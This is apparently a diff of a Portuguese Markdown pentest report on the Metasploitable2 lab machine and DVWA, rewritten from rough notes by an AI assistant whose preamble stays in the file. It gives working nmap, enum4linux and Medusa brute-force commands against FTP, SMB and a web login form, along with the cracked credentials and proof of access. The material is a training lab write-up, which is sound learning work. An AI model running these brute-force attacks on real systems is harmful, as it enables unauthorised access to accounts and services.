@@ -1,142 +1,176 @@
-# ataques de força bruta em diferentes serviços 
+Claro\! Organizar anotações de um pentest é fundamental. Um bom relatório em Markdown não só ajuda a entender os passos, mas também facilita a consulta futura.
 
-Primeiramente exportei o IP da minha máquina
+Aqui está uma versão do seu arquivo `.md` reorganizada para ficar mais clara, limpa e profissional. Eu usei cabeçalhos, blocos de código com destaque de sintaxe e listas para estruturar a informação.
+
+Você pode copiar e colar o conteúdo abaixo diretamente no seu arquivo.
+
+-----
+
+-----
+
+# Relatório de Pentest: Ataques de Força Bruta
+
+Este documento detalha os passos realizados para identificar e explorar serviços vulneráveis a ataques de força bruta em um alvo na rede local.
+
+## 1\. Fase de Reconhecimento (Scanning)
+
+O primeiro passo foi identificar as portas abertas e os serviços em execução no alvo.
+
+### 1.1. Definição do Alvo
+
+A variável de ambiente `IP` foi definida com o endereço do alvo para facilitar a execução dos comandos.
+
+```bash
 export IP=10.0.2.4
+```
 
-para a varredura inicial usei o nmap onde consegui as portas abertas
-utilizei o seguinte comando: nmap -sC -sV -Pn --open $IP -o nmap_results.txt
-onde:
- * -sC que utilizará o padrão de script
- * -sV Responsavel por trazer o serviço e a versão dos softwares rodando nas portas
- * -Pn para não pingar gerando menos ruído
- * --open para trazer apenas as portas abertas
- * $IP o IP do alvo que exportei anteriormente
- * -o redirecionará a saida para o arquivo nmap_results.txt
+### 1.2. Varredura com Nmap
 
-"não copiei todas para não ficar muito extenso"
-PORT     STATE SERVICE     VERSION
-21/tcp   open  ftp         vsftpd 2.3.4
-|_ftp-anon: Anonymous FTP login allowed (FTP code 230)
-| ftp-syst: 
-|   STAT: 
-| FTP server status:
-|      Connected to 10.0.2.3
-|      Logged in as ftp
-|      TYPE: ASCII
-|      No session bandwidth limit
-|      Session timeout in seconds is 300
-|      Control connection is plain text
-|      Data connections will be plain text
-|      vsFTPd 2.3.4 - secure, fast, stable
-|_End of status
-22/tcp   open  ssh         OpenSSH 4.7p1 Debian 8ubuntu1 (protocol 2.0)
-| ssh-hostkey: 
-|   1024 60:0f:cf:e1:c0:5f:6a:74:d6:90:24:fa:c4:d5:6c:cd (DSA)
-|_  2048 56:56:24:0f:21:1d:de:a7:2b:ae:61:b1:24:3d:e8:f3 (RSA)
-23/tcp   open  telnet      Linux telnetd
-25/tcp   open  smtp        Postfix smtpd
-| sslv2: 
-|   SSLv2 supported
-|   ciphers: 
-|     SSL2_RC4_128_EXPORT40_WITH_MD5
-|     SSL2_DES_192_EDE3_CBC_WITH_MD5
-|     SSL2_DES_64_CBC_WITH_MD5
-|     SSL2_RC2_128_CBC_WITH_MD5
-|     SSL2_RC4_128_WITH_MD5
-|_    SSL2_RC2_128_CBC_EXPORT40_WITH_MD5
-|_ssl-date: 2025-10-09T03:41:34+00:00; 0s from scanner time.
-| ssl-cert: Subject: commonName=ubuntu804-base.localdomain/organizationName=OCOSA/stateOrProvinceName=There is no such thing outside US/countryName=XX
-| Not valid before: 2010-03-17T14:07:45
-|_Not valid after:  2010-04-16T14:07:45
-|_smtp-commands: metasploitable.localdomain, PIPELINING, SIZE 10240000, VRFY, ETRN, STARTTLS, ENHANCEDSTATUSCODES, 8BITMIME, DSN
-53/tcp   open  domain      ISC BIND 9.4.2
-| dns-nsid: 
-|_  bind.version: 9.4.2
-80/tcp   open  http        Apache httpd 2.2.8 ((Ubuntu) DAV/2)
-|_http-title: Metasploitable2 - Linux
-|_http-server-header: Apache/2.2.8 (Ubuntu) DAV/2
-139/tcp  open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)
-445/tcp  open  netbios-ssn Samba smbd 3.0.20-Debian (workgroup: WORKGROUP)
+Foi utilizada a ferramenta **Nmap** para escanear o alvo. O comando abaixo foi executado para identificar portas abertas, serviços e versões.
 
-Utilizando o enum4linux consegui varios usernames salvei em um arquivo mas ainda faltava filtrar
-para ficar apenas os nomes que realmente seriam de usuarios sendo:
-msfadmin,user,backup e games
+```bash
+nmap -sC -sV -Pn --open $IP -o nmap_results.txt
+```
 
-"Criei apenas uma lista pois usarei o mesmo pra user e pass"
+  * `-sC`: Utiliza scripts padrão para obter mais informações.
+  * `-sV`: Tenta determinar a versão dos serviços em execução.
+  * `-Pn`: Não realiza ping, tratando o host como sempre online.
+  * `--open`: Mostra apenas as portas que estão abertas.
+  * `-o`: Salva a saída no formato especificado (neste caso, `nmap_results.txt`).
+
+### 1.3. Resultados do Nmap (Resumo)
+
+A varredura revelou vários serviços expostos, incluindo:
+
+```
+PORT    STATE SERVICE     VERSION
+21/tcp  open  ftp         vsftpd 2.3.4
+22/tcp  open  ssh         OpenSSH 4.7p1 Debian 8ubuntu1
+23/tcp  open  telnet      Linux telnetd
+80/tcp  open  http        Apache httpd 2.2.8 ((Ubuntu) DAV/2)
+139/tcp open  netbios-ssn Samba smbd 3.X - 4.X
+445/tcp open  netbios-ssn Samba smbd 3.0.20-Debian
+```
+
+-----
+
+## 2\. Fase de Enumeração e Preparação
+
+Com base nos serviços identificados, o próximo passo foi enumerar usuários e preparar as listas de palavras (*wordlists*) para o ataque.
+
+### 2.1. Enumeração de Usuários
+
+A ferramenta **enum4linux** foi utilizada para extrair nomes de usuários do serviço Samba. Após a extração, a lista foi filtrada para conter apenas os nomes mais prováveis:
+`msfadmin`, `user`, `backup` e `games`.
+
+### 2.2. Criação da Wordlist
+
+Para simplificar o ataque, uma única *wordlist* foi criada contendo os usuários enumerados, que seria usada tanto para nomes de usuário quanto para senhas.
+
+```bash
 echo "msfadmin\nuser\nbackup\ngames" > lista.txt
+```
 
-utilizando medusa para o bruteforce
-medusa -h $IP -U lista_usuarios.txt -P lista_senhas.txt -M ftp -t 6 -O sucesso.txt
+-----
 
--h o ip da maquina
--U lista de usuarios
--P lista de senhas
--M serviço
--t número de tarefas 
--O salva os resultados de sucesso
+## 3\. Fase de Exploração (Ataques de Força Bruta)
 
-cat sucesso.txt 
-# Medusa v.2.3 (2025-10-09 00:38:44)
-# medusa -h 10.0.2.4 -U lista.txt -P lista.txt -M ftp -t 6 -O sucesso.txt 
-2025-10-09 00:38:44 ACCOUNT FOUND: [ftp] Host: 10.0.2.4 User: msfadmin Password: msfadmin [SUCCESS]
-2025-10-09 00:38:44 ACCOUNT FOUND: [ftp] Host: 10.0.2.4 User: user Password: user [SUCCESS]
-# Medusa has finished (2025-10-09 00:38:53).
+A ferramenta **Medusa** foi escolhida para realizar os ataques de força bruta nos serviços identificados.
 
-ftp msfadmin@$IP 
-Connected to 10.0.2.4.
-220 (vsFTPd 2.3.4)
-331 Please specify the password.
-Password: msfadmin
-230 Login successful.
-Remote system type is UNIX.
-Using binary mode to transfer files.
+### 3.1. Ataque ao FTP (Porta 21)
+
+O serviço FTP foi o primeiro alvo.
+
+#### Comando
+
+```bash
+medusa -h $IP -U lista.txt -P lista.txt -M ftp -t 6 -O sucesso_ftp.txt
+```
+
+  * `-h`: Host alvo.
+  * `-U`: Arquivo com a lista de usuários.
+  * `-P`: Arquivo com a lista de senhas.
+  * `-M`: Módulo do serviço a ser atacado (ftp).
+  * `-t`: Número de threads paralelas.
+  * `-O`: Arquivo para salvar os resultados bem-sucedidos.
+
+#### Resultado
+
+O ataque foi bem-sucedido, encontrando duas credenciais válidas:
+
+```
+ACCOUNT FOUND: [ftp] Host: 10.0.2.4 User: msfadmin Password: msfadmin [SUCCESS]
+ACCOUNT FOUND: [ftp] Host: 10.0.2.4 User: user     Password: user     [SUCCESS]
+```
+
+#### Validação do Acesso
+
+O acesso foi confirmado conectando-se ao serviço FTP com a credencial `msfadmin:msfadmin`.
+
+```ftp
 ftp> ls -la
 229 Entering Extended Passive Mode (|||62867|).
 150 Here comes the directory listing.
 drwxr-xr-x    5 1000     1000         4096 May 20  2012 .
 drwxr-xr-x    6 0        0            4096 Apr 16  2010 ..
-lrwxrwxrwx    1 0        0               9 May 14  2012 .bash_history -> /dev/null
-drwxr-xr-x    4 1000     1000         4096 Apr 17  2010 .distcc
--rw-------    1 0        0            4174 May 14  2012 .mysql_history
 -rw-r--r--    1 1000     1000          586 Mar 16  2010 .profile
--rwx------    1 1000     1000            4 May 20  2012 .rhosts
-drwx------    2 1000     1000         4096 May 18  2010 .ssh
--rw-r--r--    1 1000     1000            0 May 07  2010 .sudo_as_admin_successful
 drwxr-xr-x    6 1000     1000         4096 Apr 28  2010 vulnerable
 226 Directory send OK.
+```
 
+### 3.2. Ataque ao SMB (Porta 445)
 
-testando o smb
-medusa -h $IP -U lista.txt -P lista.txt -M smbnt -t 6 -O sucesso.txt
-2025-10-09 00:53:59 ACCOUNT FOUND: [smbnt] Host: 10.0.2.4 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
-2025-10-09 00:53:59 ACCOUNT FOUND: [smbnt] Host: 10.0.2.4 User: user Password: user [SUCCESS (ADMIN$ - Access Allowed)]
+O serviço SMB foi o segundo alvo, usando o módulo `smbnt` do Medusa.
 
+#### Comando
+
+```bash
+medusa -h $IP -U lista.txt -P lista.txt -M smbnt -t 6 -O sucesso_smb.txt
+```
+
+#### Resultado
+
+O ataque também encontrou as mesmas credenciais válidas no serviço SMB.
+
+```
+ACCOUNT FOUND: [smbnt] Host: 10.0.2.4 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+ACCOUNT FOUND: [smbnt] Host: 10.0.2.4 User: user     Password: user     [SUCCESS (ADMIN$ - Access Allowed)]
+```
+
+#### Validação do Acesso
+
+A listagem de compartilhamentos foi realizada com a ferramenta **smbclient**, confirmando o acesso.
+
+```
 smbclient -L //10.0.2.4 -U msfadmin
-Password for [WORKGROUP\msfadmin]:
 
         Sharename       Type      Comment
         ---------       ----      -------
         print$          Disk      Printer Drivers
         tmp             Disk      oh noes!
-        opt             Disk      
-        IPC$            IPC       IPC Service (metasploitable server (Samba 3.0.20-Debian))
-        ADMIN$          IPC       IPC Service (metasploitable server (Samba 3.0.20-Debian))
-        msfadmin        Disk      Home Directories
-Reconnecting with SMB1 for workgroup listing.
+        IPC$            IPC       IPC Service
+        ADMIN$          IPC       IPC Service
+```
 
-        Server               Comment
-        ---------            -------
+### 3.3. Ataque a Aplicação Web (DVWA)
 
-        Workgroup            Master
-        ---------            -------
-        WORKGROUP            METASPLOITABLE
+Finalmente, um ataque de força bruta foi direcionado à página de login da aplicação web DVWA.
 
+#### Comando
 
+O comando do Medusa foi customizado para interagir com o formulário de login HTML.
 
-utilizando o medusa no dvwa
+```bash
 medusa -h 127.0.0.1 -U users.txt -P pass.txt -M http \
- -m PAGE:'/DVWA/login.php' \                 
+ -m PAGE:'/DVWA/login.php' \
  -m FORM:'username=^USER^&password=^PASS^&Login=Login' \
  -m 'FAIL=Login failed' -t 6
+```
 
-2025-10-09 02:44:27 ACCOUNT FOUND: [http] Host: 127.0.0.1 User: admin Password: password [SUCCESS]
+#### Resultado
+
+O ataque revelou a credencial de administrador da aplicação.
+
+```
+ACCOUNT FOUND: [http] Host: 127.0.0.1 User: admin Password: password [SUCCESS]
+```
